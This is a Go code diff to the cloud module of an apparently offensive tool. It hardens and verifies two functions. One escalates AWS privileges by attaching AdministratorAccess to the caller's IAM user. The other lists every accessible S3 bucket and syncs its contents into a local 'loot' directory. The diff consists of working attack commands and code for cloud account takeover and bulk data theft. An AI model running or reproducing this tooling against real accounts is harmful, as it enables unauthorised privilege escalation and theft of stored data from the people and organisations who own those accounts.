@@ -3,13 +3,27 @@ package cloud
 import (
 	"context"
 	"fmt"
+	"regexp"
 	"strings"
 
 	"github.com/0xP4X/drogonclaw-go/internal/sandbox"
+	"github.com/0xP4X/drogonclaw-go/internal/shellutil"
 )
+
+var reAWSAccessKey = regexp.MustCompile(`^[A-Z0-9]{16,32}$`)
+var reAWSSecretKey = regexp.MustCompile(`^[A-Za-z0-9/+=]{32,128}$`)
 
 // ensureAWSCLI makes sure aws-cli is installed and configured in the sandbox.
 func ensureAWSCLI(ctx context.Context, accessKey, secretKey string, sb *sandbox.Docker) error {
+	if sb == nil {
+		return fmt.Errorf("no sandbox configured; AWS CLI must run inside the sandbox")
+	}
+	if !reAWSAccessKey.MatchString(accessKey) {
+		return fmt.Errorf("invalid AWS access key format")
+	}
+	if !reAWSSecretKey.MatchString(secretKey) {
+		return fmt.Errorf("invalid AWS secret key format")
+	}
 	installCmd := "if ! command -v aws &> /dev/null; then apt-get update && apt-get install -y awscli; fi"
 	if _, err := sb.Execute(ctx, installCmd); err != nil {
 		return fmt.Errorf("failed to install aws-cli: %v", err)
@@ -105,25 +119,49 @@ func AWSEnumIAM(ctx context.Context, accessKey, secretKey string, sb *sandbox.Do
 	return out.String(), nil
 }
 
-// AWSEscalatePrivs attempts AWS privilege escalation by attaching AdministratorAccess.
-func AWSEscalatePrivs(ctx context.Context, accessKey string, sb *sandbox.Docker) (string, error) {
-	cmd := "aws iam attach-user-policy --policy-arn arn:aws:iam::aws:policy/AdministratorAccess --user-name $(aws sts get-caller-identity --query Arn --output text | awk -F/ '{print $NF}')"
+// AWSEscalatePrivs attempts AWS privilege escalation by attaching AdministratorAccess
+// and verifies the policy is actually attached before claiming success.
+func AWSEscalatePrivs(ctx context.Context, accessKey, secretKey string, sb *sandbox.Docker) (string, error) {
+	if err := ensureAWSCLI(ctx, accessKey, secretKey, sb); err != nil {
+		return "", err
+	}
+	userCmd := `aws sts get-caller-identity --query Arn --output text 2>&1 | awk -F/ '{print $NF}'`
+	user, err := sb.Execute(ctx, userCmd)
+	if err != nil || strings.TrimSpace(user) == "" {
+		return "", fmt.Errorf("could not determine caller identity: %v\nOutput: %s", err, user)
+	}
+	user = strings.TrimSpace(user)
+	cmd := fmt.Sprintf("aws iam attach-user-policy --policy-arn arn:aws:iam::aws:policy/AdministratorAccess --user-name %s 2>&1", shellutil.Quote(user))
 	out, err := sb.Execute(ctx, cmd)
 	if err != nil {
 		return "", fmt.Errorf("privilege escalation failed: %v\nOutput: %s", err, out)
 	}
-	return fmt.Sprintf("[+] Privilege Escalation Successful.\nOutput: %s", out), nil
+	verifyCmd := fmt.Sprintf(`aws iam list-attached-user-policies --user-name %s --query "AttachedPolicies[?PolicyArn=='arn:aws:iam::aws:policy/AdministratorAccess'].PolicyName" --output text 2>&1`, shellutil.Quote(user))
+	verify, err := sb.Execute(ctx, verifyCmd)
+	if err != nil {
+		return "", fmt.Errorf("failed to verify attached policy: %v\nOutput: %s", err, verify)
+	}
+	if strings.TrimSpace(verify) == "" || strings.Contains(strings.ToLower(verify), "accessdenied") || strings.Contains(strings.ToLower(verify), "error") {
+		return "", fmt.Errorf("AdministratorAccess is not attached; escalation did not succeed. Output: %s", verify)
+	}
+	return fmt.Sprintf("[+] AdministratorAccess attached to %s and verified.\nAttach output: %s\nVerification: %s", user, strings.TrimSpace(out), strings.TrimSpace(verify)), nil
 }
 
 // AWSDumpS3 enumerates accessible S3 buckets and syncs all content to a local loot directory.
-func AWSDumpS3(ctx context.Context, accessKey string, sb *sandbox.Docker) (string, error) {
+func AWSDumpS3(ctx context.Context, accessKey, secretKey string, sb *sandbox.Docker) (string, error) {
+	if err := ensureAWSCLI(ctx, accessKey, secretKey, sb); err != nil {
+		return "", err
+	}
 	buckets, err := sb.Execute(ctx, "aws s3 ls 2>&1")
 	if err != nil {
 		return "", fmt.Errorf("failed to list buckets: %v", err)
 	}
 
 	if strings.TrimSpace(buckets) == "" {
-		return "[-] No S3 buckets found or access denied.", nil
+		return "[-] No S3 buckets found (empty account or no ListBuckets permission).", nil
+	}
+	if strings.Contains(strings.ToLower(buckets), "accessdenied") || strings.Contains(strings.ToLower(buckets), "an error occurred") {
+		return "", fmt.Errorf("failed to list buckets: %s", strings.TrimSpace(buckets))
 	}
 
 	var out strings.Builder
@@ -136,21 +174,23 @@ func AWSDumpS3(ctx context.Context, accessKey string, sb *sandbox.Docker) (strin
 	}
 
 	// Extract bucket names (format: "YYYY-MM-DD HH:MM:SS bucket-name")
-	parseCmd := `aws s3 ls 2>/dev/null | awk '{print $3}'`
+	parseCmd := `aws s3 ls 2>/dev/null | awk 'NF==3 {print $3}'`
 	bucketNames, err := sb.Execute(ctx, parseCmd)
 	if err != nil || strings.TrimSpace(bucketNames) == "" {
 		out.WriteString("[!] Could not parse bucket names for sync.\n")
 		return out.String(), nil
 	}
+	validBucket := regexp.MustCompile(`^[a-z0-9][a-z0-9.-]{1,61}[a-z0-9]$`)
 
 	out.WriteString("=== Syncing Bucket Contents ===\n")
 	for _, name := range strings.Split(strings.TrimSpace(bucketNames), "\n") {
 		name = strings.TrimSpace(name)
-		if name == "" {
+		if !validBucket.MatchString(name) {
+			out.WriteString(fmt.Sprintf("[!] Skipping invalid bucket name: %q\n", name))
 			continue
 		}
 		lootPath := fmt.Sprintf("/tmp/loot/s3/%s", name)
-		syncCmd := fmt.Sprintf("aws s3 sync s3://%s %s --no-progress 2>&1 | tail -5", name, lootPath)
+		syncCmd := fmt.Sprintf("aws s3 sync s3://%s %s --no-progress 2>&1 | tail -5", name, shellutil.Quote(lootPath))
 		syncOut, syncErr := sb.Execute(ctx, syncCmd)
 		if syncErr != nil {
 			out.WriteString(fmt.Sprintf("[!] %s — sync failed: %v\n", name, syncErr))
